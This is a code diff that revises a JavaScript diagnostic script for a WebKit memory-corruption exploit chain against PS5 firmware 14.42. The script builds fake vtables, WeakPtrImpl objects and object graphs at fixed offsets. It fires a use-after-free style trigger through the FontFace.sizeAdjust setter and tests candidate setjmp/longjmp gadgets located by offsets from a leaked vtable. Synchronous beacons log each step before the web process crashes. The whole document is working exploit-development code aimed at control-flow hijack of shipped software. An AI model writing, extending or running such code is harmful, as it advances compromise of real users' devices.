@@ -1,16 +1,16 @@
-// Probe v10 diagnostics for the K1 trigger (PS5 14.42). Loaded after
+// Probe v11 diagnostics for the K1 trigger (PS5 14.42). Loaded after
 // k1-locate-v7.js and before k1-test-v8.js.
 // - k1_attr_probe(face): FontFace.sizeAdjust exposure and setter parse check.
 // - k1_sync_mark(tag, data): synchronous XHR beacon to /beacon/<tag>. It
 //   returns before the next native call, so the host log keeps the mark if
 //   that call kills the WebProcess (sendBeacon can be dropped on a crash).
 // - k1_do_fire(kind): one trigger call through k1_fire_attr. k1_exec calls
-//   this one helper at one call site for every step, so the setjmp step and
-//   the longjmp step use the same JS/C stack chain (the saved stack must line
-//   up when longjmp resumes the setjmp context; 14.20 elnino does the same).
+//   this one helper at one call site for the relay, callable, setjmp and
+//   longjmp steps, so the setjmp and longjmp steps use the same JS/C stack
+//   chain (the saved stack must line up when longjmp resumes the setjmp
+//   context; 14.20 elnino does the same).
 // - k1_cf_counts(cf): P45 read of CF+0x60 (m_clients op count) and CF+0x64
-//   (m_clients max count). iterateClients calls computeSize() first, which
-//   writes op=0 and max=2*size; the set step loop writes op=1 for one client.
+//   (m_clients max count).
 // - k1_diag_make(env): step helpers for the live CF+0x58 graph. Each step has
 //   prepare(st) (stage writes, logs, sync mark before the trigger) and
 //   finish(st, err) (result reads, logs, sync mark after the trigger); only
@@ -20,6 +20,11 @@
 //   object = g+0x900. The graph keeps W64(0xb0, W - 1): the WeakPtr that
 //   WeakHashSet::forEach builds refs the WeakPtrImpl at graph+0xb0 once, so
 //   the observer m_callback word at graph+0xb0 equals W during the callback.
+//   The graph also keeps W64(0x20, graph+0x80): the fake client's
+//   weakPtrFactory.m_impl points to the fake WeakPtrImpl at graph+0x80
+//   (m_ptr = fake client at graph+0x18). Run 11/12 (v10) showed cfOp 7 -> 2
+//   with no callback; a client `contains()` check in iterateClients adds one
+//   op and fails when this factory is null (hypothesis, not proven).
 //   Steps (all trigger kind 'sa': sizeAdjust 111%/110%, as in elnino):
 //   1 relayRef: fake stage vtable (slot0/slot1 = empty stub -0x31971c8,
 //     slot2 = real CSSFontFaceSet::ref, client vtable slot 6), W+0 = fake
@@ -32,15 +37,14 @@
 //     clientRef(argObj); argObj+0x10 moves 0x21 -> 0x22. The table is read
 //     live first: slot0 must be the empty stub (VT - 0x31971c8, the same
 //     function as client vtable slot 4) and slot2 must be VT - 0x29a9078.
+//     This step runs after step 1 whether step 1 hits or misses.
 //   2 setjmpTest: same wrapper, W+8 = jmp_buf at g+0x800 (separate from W:
 //     the wrapper vtable word at W+0 must not overlap jmp_buf+0 = saved
 //     RIP), W+0x10 = candidate setjmp. ok via k1_sj_ok on the jmp_buf.
 //   3 longjmpTest: wrapper rebuilt for candidate longjmp with the same
 //     jmp_buf; longjmp resumes the step-2 context and the setter returns.
-//   probes 4A..4E: fallback only if step 1 misses; stage vtable copy as the
-//     fake client vtable (no libc call).
-const K1_DISPLAY_VALUES = ['block', 'swap'];
-const K1_UR_VALUES = ['U+0-10FFFF', 'U+1-10FFFE'];
+//   v11 drops the v10 fallback probes 4A..4E: both v10 boots died in 4A
+//   (stage copy of the client vtable as fake client vtable).
 const K1_CALLABLE_OFF = 0x400;
 const K1_CALLABLE_VT_OFF = 0x600;
 const K1_JMPBUF_OFF = 0x800;
@@ -49,20 +53,11 @@ const K1_FAKE_ARG_INIT = 0x21;
 const K1_CALLABLE_TABLE_DELTA = -0x3e878;
 const K1_CALLABLE_SLOT0_DELTA = -0x31971c8;
 const K1_CALLABLE_SLOT2_DELTA = -0x29a9078;
-let k1_display_toggle = 0;
-let k1_ur_toggle = 0;
 
 function k1_fire_attr(kind) {
-  if (kind === 'sa') {
-    k1_adjust_toggle ^= 1;
-    k1_target_face.sizeAdjust = K1_SIZE_ADJUST[k1_adjust_toggle];
-  } else if (kind === 'display') {
-    k1_display_toggle ^= 1;
-    k1_target_face.display = K1_DISPLAY_VALUES[k1_display_toggle];
-  } else {
-    k1_ur_toggle ^= 1;
-    k1_target_face.unicodeRange = K1_UR_VALUES[k1_ur_toggle];
-  }
+  if (kind !== 'sa') throw new Error('K1_KIND');
+  k1_adjust_toggle ^= 1;
+  k1_target_face.sizeAdjust = K1_SIZE_ADJUST[k1_adjust_toggle];
 }
 
 function k1_err_text(e) {
@@ -139,6 +134,7 @@ function k1_diag_make(env) {
   const callableVt = backing + vOff;
   const jmpBuf = backing + jmpOff;
   const argObj = backing + argOff;
+  const wrapperImpl = backing + g + 0x80;
   // Empty function stub: vt - 0x31971c8 is client vtable slot 4 and slot 0
   // of the callable table candidate.
   const stub = vt + K1_CALLABLE_SLOT0_DELTA;
@@ -249,14 +245,6 @@ function k1_diag_make(env) {
           '|cycles=' + fr_stage,
       );
       k1_sync_mark('K1-SYNC-3', 'step=3|longjmp|kind=' + st.kind + '|lj=' + hex64(st.fn) + '|cycles=' + fr_stage);
-    } else if (st.op === 'probe') {
-      for (let i = 0; i < 8; i++) k1_w64(stageView, vOff + i * 8, stub);
-      if (st.s4) k1_w64(stageView, vOff + 0x20, st.s4);
-      if (st.s6) k1_w64(stageView, vOff + 0x30, st.s6);
-      if (st.s7) k1_w64(stageView, vOff + 0x38, st.s7);
-      k1_pack_graph(stageView, backing, cf + 0xa0, callable);
-      k1_w64(stageView, g + 0x18, callableVt);
-      k1_sync_mark('K1-SYNC-' + st.tag, 'probe=' + st.tag + '|kind=' + st.kind + '|cycles=' + fr_stage);
     } else {
       throw new Error('K1_STEP_OP');
     }
@@ -270,6 +258,7 @@ function k1_diag_make(env) {
       const g78 = stageView.getUint32(g + 0x78, true);
       const g7c = stageView.getUint32(g + 0x7c, true);
       const gb0 = k1_read_stage_qword(stageView, g + 0xb0);
+      const g20 = k1_read_stage_qword(stageView, g + 0x20);
       const d =
         'step=1|relay-ref|kind=' + st.kind +
         '|arg10=0x' + hex32(arg10) +
@@ -277,6 +266,7 @@ function k1_diag_make(env) {
         '|g78=' + g78 +
         '|g7c=' + g7c +
         '|gb0ok=' + (gb0 === callable - 1 ? 1 : 0) +
+        '|g20ok=' + (g20 === wrapperImpl ? 1 : 0) +
         '|cfOp=' + cnt.op +
         '|cfMax=' + cnt.max +
         '|err=' + err +
@@ -338,20 +328,8 @@ function k1_diag_make(env) {
       post('K1-POST-3', 'MEASURE-K1-LJ-POST', d);
       return { ok: true };
     }
-    if (st.op === 'probe') {
-      const d =
-        'probe=' + st.tag +
-        '|kind=' + st.kind +
-        '|c28=0x' + hex32(c28) +
-        '|cfOp=' + cnt.op +
-        '|cfMax=' + cnt.max +
-        '|err=' + err +
-        '|cycles=' + fr_stage;
-      post('K1-POST-' + st.tag, 'MEASURE-K1-PROBE', d);
-      return { ok: false };
-    }
     throw new Error('K1_STEP_OP');
   };
 
-  return { prepare, finish, clientRef, clientDeref, callable, jmpBuf };
+  return { prepare, finish, clientRef, callable, jmpBuf };
 }
